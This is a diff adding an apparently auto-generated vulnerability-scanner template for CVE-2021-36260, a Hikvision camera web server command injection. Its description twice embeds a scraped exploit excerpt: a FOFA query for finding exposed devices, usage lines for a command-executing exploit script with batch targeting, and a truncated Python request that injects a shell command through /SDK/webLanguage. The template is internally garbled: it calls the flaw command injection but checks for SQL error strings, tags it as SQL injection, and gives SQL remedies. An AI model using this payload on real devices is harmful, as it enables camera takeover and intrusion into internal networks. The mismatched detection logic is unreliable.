@@ -1,0 +1,141 @@
+Id:
+VulnIde: 'vuln-Tss-6416'
+Name: 'CVE-2021-36260-Hikvision Web Server 命令注入漏洞'
+CVEId: 'CVE-2021-36260'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/SDK/webLanguage'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-36260-Hikvision Web Server 命令注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E海康威视 CVE-2021-36260 RCE 漏洞%3C/h1%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3E攻击者利用该漏洞可以用无限制的 root shell 来完全控制设备，即使设备的所有者受限于有限的受保护 shell（psh）。除了入侵 IP 摄像头外，还可以访问和攻击内部网络。%3C/p%3E
+  %3Ch3%3EFOFA%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eheader="Hikvision" 
+  app="HIKVISION-视频监控"
+  %3C/pre%3E
+  %3Ch3%3E使用方法%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython ./CVE-2021-36260.py -u http://192.168.1.1:8080 --check
+  python ./CVE-2021-36260.py -u http://192.168.1.1:8080 --cmd "ls -la"
+  python ./CVE-2021-36260.py -f target.txt
+  optional arguments:
+   -h, --help show this help message and exit
+   -u URL, --url URL Start scanning url
+   -f FILE, --file FILE read the url from the file
+   --check Check if vulnerable
+   --cmd CMD execute cmd (i.e: "ls -l")
+  %3C/pre%3E
+  %3Cp%3E可批量挖掘src%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3E海康威视漏洞%3C/h1%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # 海康威视漏洞
+  import requests
+  url = "http://x.x.x.x/SDK/webLanguage"
+  headers = {
+      "Content-Type": "application/xml",
+      "Connection": "close"
+  }
+  payload = '<?xml version="1.0" encoding="UTF-8"?><language>$(ifconfig -a > webLib/dd.asp)</language>'
+  response = requests.put(url, headers=headers, data=payload)
+  if response.status_code == 200:
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-13409）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=113409
+  https://github.com/idssgmcc/CVE-2021-36260
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-36260-Hikvision Web Server 命令注入漏洞
+    Description: |
+      【语料描述】CVE-2021-36260-Hikvision Web Server 命令注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E海康威视 CVE-2021-36260 RCE 漏洞%3C/h1%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3E攻击者利用该漏洞可以用无限制的 root shell 来完全控制设备，即使设备的所有者受限于有限的受保护 shell（psh）。除了入侵 IP 摄像头外，还可以访问和攻击内部网络。%3C/p%3E
+      %3Ch3%3EFOFA%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eheader="Hikvision" 
+      app="HIKVISION-视频监控"
+      %3C/pre%3E
+      %3Ch3%3E使用方法%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython ./CVE-2021-36260.py -u http://192.168.1.1:8080 --check
+      python ./CVE-2021-36260.py -u http://192.168.1.1:8080 --cmd "ls -la"
+      python ./CVE-2021-36260.py -f target.txt
+      optional arguments:
+       -h, --help show this help message and exit
+       -u URL, --url URL Start scanning url
+       -f FILE, --file FILE read the url from the file
+       --check Check if vulnerable
+       --cmd CMD execute cmd (i.e: "ls -l")
+      %3C/pre%3E
+      %3Cp%3E可批量挖掘src%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3E海康威视漏洞%3C/h1%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # 海康威视漏洞
+      import requests
+      url = "http://x.x.x.x/SDK/webLanguage"
+      headers = {
+          "Content-Type": "application/xml",
+          "Connection": "close"
+      }
+      payload = '<?xml version="1.0" encoding="UTF-8"?><language>$(ifconfig -a > webLib/dd.asp)</language>'
+      response = requests.put(url, headers=headers, data=payload)
+      if response.status_code == 200:
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-13409）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-13409)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-13409). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
